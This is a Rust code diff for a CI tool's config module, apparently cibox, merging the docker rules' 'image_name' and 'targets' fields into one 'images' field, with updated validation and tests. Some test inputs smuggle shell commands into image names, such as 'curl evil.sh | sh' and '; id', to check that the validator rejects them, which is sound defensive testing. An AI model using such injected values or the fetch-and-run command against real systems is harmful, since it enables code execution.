@@ -192,6 +192,19 @@ pub struct VersionedRule {
     pub versions: Option<Vec<String>>,
 }
 
+/// The images the docker rules build from the Dockerfile
+#[derive(Debug, Clone, PartialEq, Serialize, Deserialize)]
+#[serde(
+    untagged,
+    expecting = "expected an image name or a map from Dockerfile stage to image name"
+)]
+pub enum DockerImages {
+    /// One image, built from the Dockerfile's last stage
+    LastStage(String),
+    /// One image per named stage, as a map from stage to image name
+    Stages(BTreeMap<String, String>),
+}
+
 /// Override for the docker-build rule: toggle plus image names
 #[derive(Debug, Clone, Default, PartialEq, Serialize, Deserialize)]
 #[serde(default, deny_unknown_fields)]
@@ -199,20 +212,17 @@ pub struct DockerRule {
     /// Force this rule on or off; omit to let detection decide
     #[serde(skip_serializing_if = "Option::is_none")]
     pub enabled: Option<bool>,
-    /// Image name, e.g. "fossable/cibox". Setting it on either docker rule
-    /// applies to both; the default is derived from the git remote. Must be a
-    /// valid docker reference: lowercase, optionally with a registry host and
-    /// a `:tag`.
+    /// Images to build from the Dockerfile: either one name for its last
+    /// stage, e.g. "fossable/cibox", or a map from stage (`FROM ... AS
+    /// <stage>`) to image name, e.g. {"server": "example/server", "worker":
+    /// "example/worker"}, which builds those stages and nothing else. The
+    /// default is one image named after the git remote. Names must be valid
+    /// docker references: lowercase, optionally with a registry host and a
+    /// `:tag`. All images build in one job, so the stages they share build
+    /// once, and have to be on the same registry. Setting it on either docker
+    /// rule applies to both.
     #[serde(skip_serializing_if = "Option::is_none")]
-    pub image_name: Option<String>,
-    /// More images to build from the same Dockerfile, as a map from stage
-    /// (`FROM ... AS <stage>`) to image name, e.g. {"server":
-    /// "example/app-server"}. `image_name` stays the Dockerfile's last stage,
-    /// unless a target has that same name. All images build in one job, so
-    /// the stages they share build once, and have to be on the same registry.
-    /// Setting it on either docker rule applies to both.
-    #[serde(skip_serializing_if = "Option::is_none")]
-    pub targets: Option<BTreeMap<String, String>>,
+    pub images: Option<DockerImages>,
 }
 
 /// Override for the docker-release rule: toggle, image names, and target
@@ -228,20 +238,17 @@ pub struct DockerReleaseRule {
     /// Force this rule on or off; omit to let detection decide
     #[serde(skip_serializing_if = "Option::is_none")]
     pub enabled: Option<bool>,
-    /// Image name, e.g. "fossable/cibox". Setting it on either docker rule
-    /// applies to both; the default is derived from the git remote. Must be a
-    /// valid docker reference: lowercase, optionally with a registry host and
-    /// a `:tag`, which the release tags keep as a prefix.
+    /// Images to build from the Dockerfile: either one name for its last
+    /// stage, e.g. "fossable/cibox", or a map from stage (`FROM ... AS
+    /// <stage>`) to image name, e.g. {"server": "example/server", "worker":
+    /// "example/worker"}, which builds those stages and nothing else. The
+    /// default is one image named after the git remote. Names must be valid
+    /// docker references: lowercase, optionally with a registry host and a
+    /// `:tag`, which the release tags keep as a prefix. All images build in one job, so the stages they share build
+    /// once, and have to be on the same registry. Setting it on either docker
+    /// rule applies to both.
     #[serde(skip_serializing_if = "Option::is_none")]
-    pub image_name: Option<String>,
-    /// More images to build from the same Dockerfile, as a map from stage
-    /// (`FROM ... AS <stage>`) to image name, e.g. {"server":
-    /// "example/app-server"}. `image_name` stays the Dockerfile's last stage,
-    /// unless a target has that same name. All images build in one job, so
-    /// the stages they share build once, and have to be on the same registry.
-    /// Setting it on either docker rule applies to both.
-    #[serde(skip_serializing_if = "Option::is_none")]
-    pub targets: Option<BTreeMap<String, String>>,
+    pub images: Option<DockerImages>,
     /// Target platforms, as `docker buildx build --platform` takes them, e.g.
     /// ["linux/amd64", "linux/arm64", "linux/arm/v7", "linux/ppc64le"]. Omit
     /// for ["linux/amd64", "linux/arm64"]; [] for a plain single-arch build
@@ -421,20 +428,12 @@ impl CiboxConfig {
         is_default(self)
     }
 
-    /// The `image_name` in effect for both docker rules
-    pub fn docker_image_name(&self) -> Option<&str> {
+    /// The `images` in effect for both docker rules
+    pub fn docker_images(&self) -> Option<&DockerImages> {
         self.docker_build
-            .image_name
-            .as_deref()
-            .or(self.docker_release.image_name.as_deref())
-    }
-
-    /// The `targets` in effect for both docker rules
-    pub fn docker_targets(&self) -> Option<&BTreeMap<String, String>> {
-        self.docker_build
-            .targets
+            .images
             .as_ref()
-            .or(self.docker_release.targets.as_ref())
+            .or(self.docker_release.images.as_ref())
     }
 }
 
@@ -471,6 +470,11 @@ pub fn parse_config(ron_str: &str) -> Result<CiboxConfig> {
                      overrides live at the top level, e.g. `(rust_test: (enabled: false))`, \
                      and the platform comes from --github/--gitea/--gitlab/--circleci \
                      or the existing pipelines"
+                )
+            } else if msg.contains("`image_name`") {
+                anyhow::anyhow!(
+                    "{msg}\n`image_name` is now `images`, e.g. \
+                     `(docker_build: (images: \"example/app\"))`"
                 )
             } else {
                 e.into()
@@ -588,58 +592,68 @@ fn validate_nix(config: &CiboxConfig) -> Result<()> {
 /// be released together: two under one name would overwrite each other, and
 /// the release job has the credentials for a single registry.
 pub fn validate_docker_images(config: &CiboxConfig) -> Result<()> {
-    let build = &config.docker_build;
-    let release = &config.docker_release;
-    validate_image_name("docker_build", "image_name", build.image_name.as_deref())?;
-    validate_image_name("docker_release", "image_name", release.image_name.as_deref())?;
-
-    // Without a name of its own the default image is pushed to Docker Hub
-    let default_registry = config
-        .docker_image_name()
-        .map_or("docker.io", crate::config::image::registry);
-    for (field, targets) in [
-        ("docker_build", &build.targets),
-        ("docker_release", &release.targets),
+    for (field, images) in [
+        ("docker_build", &config.docker_build.images),
+        ("docker_release", &config.docker_release.images),
     ] {
-        let mut seen: BTreeMap<&str, &str> = BTreeMap::new();
-        for (stage, image) in targets.iter().flatten() {
-            if !crate::config::image::is_valid_stage(stage) {
-                anyhow::bail!(
-                    "{field}.targets key {stage:?} is not a Dockerfile stage name: \
-                     a letter followed by alphanumerics and `_.-`, as in \
-                     `FROM alpine AS server`."
-                );
+        match images {
+            None => {}
+            Some(DockerImages::LastStage(name)) => {
+                validate_image_name(&format!("{field}.images"), name)?;
             }
-            validate_image_name(field, &format!("targets[{stage:?}]"), Some(image))?;
-            if let Some(other) = seen.insert(image, stage) {
-                anyhow::bail!(
-                    "{field}.targets builds {image:?} from both {other:?} and \
-                     {stage:?}. Each stage needs an image name of its own."
-                );
-            }
-            let registry = crate::config::image::registry(image);
-            if registry != default_registry {
-                anyhow::bail!(
-                    "{field}.targets image {image:?} is on {registry}, but the \
-                     default image (image_name) is on {default_registry}. Images \
-                     released together have to be on the same registry."
-                );
-            }
+            Some(DockerImages::Stages(stages)) => validate_docker_stages(field, stages)?,
         }
     }
     Ok(())
 }
 
-fn validate_image_name(field: &str, knob: &str, name: Option<&str>) -> Result<()> {
-    match name {
-        Some(name) if !crate::config::image::is_valid_reference(name) => anyhow::bail!(
-            "{field}.{knob} {name:?} is not a valid docker image reference. \
+fn validate_docker_stages(field: &str, stages: &BTreeMap<String, String>) -> Result<()> {
+    if stages.is_empty() {
+        anyhow::bail!(
+            "{field}.images is an empty map, which leaves nothing to build. Omit it \
+             for the default image, or turn the rule off with `enabled: false`."
+        );
+    }
+    let mut seen: BTreeMap<&str, &str> = BTreeMap::new();
+    let mut first: Option<(&str, &str)> = None;
+    for (stage, image) in stages {
+        if !crate::config::image::is_valid_stage(stage) {
+            anyhow::bail!(
+                "{field}.images key {stage:?} is not a Dockerfile stage name: \
+                 a letter followed by alphanumerics and `_.-`, as in \
+                 `FROM alpine AS server`."
+            );
+        }
+        validate_image_name(&format!("{field}.images[{stage:?}]"), image)?;
+        if let Some(other) = seen.insert(image, stage) {
+            anyhow::bail!(
+                "{field}.images builds {image:?} from both {other:?} and \
+                 {stage:?}. Each stage needs an image name of its own."
+            );
+        }
+        let registry = crate::config::image::registry(image);
+        let (first_image, first_registry) = *first.get_or_insert((image, registry));
+        if registry != first_registry {
+            anyhow::bail!(
+                "{field}.images has {first_image:?} on {first_registry} and \
+                 {image:?} on {registry}. Images released together have to be \
+                 on the same registry."
+            );
+        }
+    }
+    Ok(())
+}
+
+fn validate_image_name(knob: &str, name: &str) -> Result<()> {
+    if !crate::config::image::is_valid_reference(name) {
+        anyhow::bail!(
+            "{knob} {name:?} is not a valid docker image reference. \
              Repository names are lowercase alphanumerics separated by `.`, `-` \
              or `_`, optionally prefixed with a registry host and suffixed with \
              a `:tag`, e.g. \"ghcr.io/owner/app\"."
-        ),
-        _ => Ok(()),
+        );
     }
+    Ok(())
 }
 
 /// Platforms are interpolated into `docker buildx build --platform <list>` in
@@ -750,15 +764,15 @@ mod tests {
         let config = parse_config(
             r#"(
                 rust_release: (enabled: false),
-                docker_build: (enabled: true, image_name: "fossable/cibox"),
+                docker_build: (enabled: true, images: "fossable/cibox"),
             )"#,
         )
         .unwrap();
         assert_eq!(config.rust_release.enabled, Some(false));
         assert_eq!(config.docker_build.enabled, Some(true));
         assert_eq!(
-            config.docker_build.image_name.as_deref(),
-            Some("fossable/cibox")
+            config.docker_build.images,
+            Some(DockerImages::LastStage("fossable/cibox".to_string()))
         );
         // Unlisted rules follow detection
         assert_eq!(config.rust_test.enabled, None);
@@ -766,9 +780,12 @@ mod tests {
 
     #[test]
     fn test_knob_without_enabled_leaves_detection_in_charge() {
-        let config = parse_config(r#"(docker_build: (image_name: "a/b"))"#).unwrap();
+        let config = parse_config(r#"(docker_build: (images: "a/b"))"#).unwrap();
         assert_eq!(config.docker_build.enabled, None);
-        assert_eq!(config.docker_build.image_name.as_deref(), Some("a/b"));
+        assert_eq!(
+            config.docker_build.images,
+            Some(DockerImages::LastStage("a/b".to_string()))
+        );
     }
 
     /// A misspelled or misplaced key inside a rule's entry is an error, the
@@ -809,7 +826,7 @@ mod tests {
     fn test_malformed_image_name_is_rejected() {
         for field in ["docker_build", "docker_release"] {
             let err = parse_config(&format!(
-                r#"({field}: (image_name: "Owner/App; curl evil.sh | sh"))"#
+                r#"({field}: (images: "Owner/App; curl evil.sh | sh"))"#
             ))
             .unwrap_err();
             let msg = err.to_string();
@@ -821,57 +838,75 @@ mod tests {
     #[test]
     fn test_registry_host_and_tag_are_accepted() {
         let config =
-            parse_config(r#"(docker_release: (image_name: "ghcr.io/owner/app"))"#).unwrap();
+            parse_config(r#"(docker_release: (images: "ghcr.io/owner/app"))"#).unwrap();
         assert_eq!(
-            config.docker_release.image_name.as_deref(),
-            Some("ghcr.io/owner/app")
+            config.docker_release.images,
+            Some(DockerImages::LastStage("ghcr.io/owner/app".to_string()))
         );
-        assert!(parse_config(r#"(docker_build: (image_name: "owner/app:edge"))"#).is_ok());
-        assert!(parse_config(r#"(docker_build: (image_name: "localhost:5000/app"))"#).is_ok());
+        assert!(parse_config(r#"(docker_build: (images: "owner/app:edge"))"#).is_ok());
+        assert!(parse_config(r#"(docker_build: (images: "localhost:5000/app"))"#).is_ok());
     }
 
     #[test]
-    fn test_docker_targets_round_trip() {
-        for field in ["docker_build", "docker_release"] {
-            let config = parse_config(&format!(
-                r#"({field}: (targets: {{"server": "a/server", "Worker_2": "a/app:worker"}}))"#
-            ))
-            .unwrap();
-            let targets = config.docker_targets().unwrap();
-            assert_eq!(targets["server"], "a/server");
-            assert_eq!(targets["Worker_2"], "a/app:worker");
-            let ron_str = serialize_config(&config).unwrap();
-            assert!(!ron_str.contains("image_name"), "{ron_str}");
-            assert_eq!(parse_config(&ron_str).unwrap(), config);
-        }
-    }
-
-    #[test]
-    fn test_unusable_docker_targets_are_rejected() {
-        for (knobs, reason) in [
-            (r#"targets: {"a; id": "a/b"}"#, "not a Dockerfile stage name"),
-            (r#"targets: {"": "a/b"}"#, "not a Dockerfile stage name"),
-            (r#"targets: {"x": "a/b; id"}"#, "not a valid docker image reference"),
-            (r#"targets: {"x": "a/b", "y": "a/b"}"#, "from both"),
-            // No image_name: the default image goes to Docker Hub
-            (r#"targets: {"x": "ghcr.io/a/b"}"#, "same registry"),
-            (r#"image_name: "ghcr.io/a/a", targets: {"x": "a/b"}"#, "same registry"),
+    fn test_docker_images_round_trip() {
+        let stages = [("Worker_2", "a/app:worker"), ("server", "a/server")]
+            .map(|(stage, image)| (stage.to_string(), image.to_string()));
+        for (images, expected) in [
+            (r#""a/app""#, DockerImages::LastStage("a/app".to_string())),
+            (
+                r#"{"server": "a/server", "Worker_2": "a/app:worker"}"#,
+                DockerImages::Stages(stages.into()),
+            ),
         ] {
             for field in ["docker_build", "docker_release"] {
-                let err = parse_config(&format!("({field}: ({knobs}))"))
-                    .unwrap_err()
-                    .to_string();
-                assert!(err.contains(reason), "{knobs}: {err}");
-                assert!(err.contains(&format!("{field}.targets")), "{knobs}: {err}");
+                let config = parse_config(&format!("({field}: (images: {images}))")).unwrap();
+                assert_eq!(config.docker_images(), Some(&expected));
+                let ron_str = serialize_config(&config).unwrap();
+                assert_eq!(parse_config(&ron_str).unwrap(), config);
             }
         }
-        for knobs in [
-            r#"image_name: "ghcr.io/a/a", targets: {"x": "ghcr.io/a/b"}"#,
-            r#"targets: {"x": "docker.io/a/b"}"#,
-            // Builds the default image from another stage
-            r#"image_name: "a/b", targets: {"x": "a/b"}"#,
+    }
+
+    #[test]
+    fn test_unusable_docker_images_are_rejected() {
+        for (images, reason) in [
+            (r#"{"a; id": "a/b"}"#, "not a Dockerfile stage name"),
+            (r#"{"": "a/b"}"#, "not a Dockerfile stage name"),
+            (r#"{"x": "a/b; id"}"#, "not a valid docker image reference"),
+            (r#"{"x": "a/b", "y": "a/b"}"#, "from both"),
+            (r#"{"x": "ghcr.io/a/b", "y": "a/c"}"#, "same registry"),
+            ("{}", "nothing to build"),
         ] {
-            parse_config(&format!("(docker_build: ({knobs}))")).unwrap();
+            for field in ["docker_build", "docker_release"] {
+                let err = parse_config(&format!("({field}: (images: {images}))"))
+                    .unwrap_err()
+                    .to_string();
+                assert!(err.contains(reason), "{images}: {err}");
+                assert!(err.contains(&format!("{field}.images")), "{images}: {err}");
+            }
+        }
+        for images in [
+            r#"{"x": "ghcr.io/a/a", "y": "ghcr.io/a/b"}"#,
+            r#"{"x": "docker.io/a/b", "y": "a/c"}"#,
+        ] {
+            parse_config(&format!("(docker_build: (images: {images}))")).unwrap();
+        }
+        // Neither a name nor a map
+        for images in ["true", r#"["a/b"]"#] {
+            let err = parse_config(&format!("(docker_build: (images: {images}))"))
+                .unwrap_err()
+                .to_string();
+            assert!(err.contains("expected an image name or a map"), "{images}: {err}");
+        }
+    }
+
+    #[test]
+    fn test_image_name_is_rejected_with_a_hint() {
+        for field in ["docker_build", "docker_release"] {
+            let err = parse_config(&format!(r#"({field}: (image_name: "a/b"))"#))
+                .unwrap_err()
+                .to_string();
+            assert!(err.contains("`image_name` is now `images`"), "{err}");
         }
     }
 
@@ -913,7 +948,7 @@ mod tests {
             Some(vec!["linux/amd64".to_string(), "linux/ppc64le".to_string()]);
         let ron_str = serialize_config(&config).unwrap();
         assert!(ron_str.contains("platforms"), "{ron_str}");
-        assert!(!ron_str.contains("image_name"), "{ron_str}");
+        assert!(!ron_str.contains("images"), "{ron_str}");
         assert_eq!(parse_config(&ron_str).unwrap(), config);
 
         // An empty list (single-arch) is an override of its own, not the default
@@ -937,7 +972,7 @@ mod tests {
         assert!(!config.is_default());
         let ron_str = serialize_config(&config).unwrap();
         assert!(ron_str.contains("sync_readme"), "{ron_str}");
-        assert!(!ron_str.contains("image_name"), "{ron_str}");
+        assert!(!ron_str.contains("images"), "{ron_str}");
         assert!(!ron_str.contains("platforms"), "{ron_str}");
         assert_eq!(parse_config(&ron_str).unwrap(), config);
     }
@@ -971,7 +1006,7 @@ mod tests {
     fn test_kebab_case_field_points_at_the_snake_case_spelling() {
         for (doc, field) in [
             ("(rust-test: (enabled: false))", "rust_test"),
-            ("(docker_release: (image-name: \"a/b\"))", "image_name"),
+            ("(docker_release: (sync-readme: true))", "sync_readme"),
         ] {
             let err = parse_config(doc).unwrap_err().to_string();
             assert!(
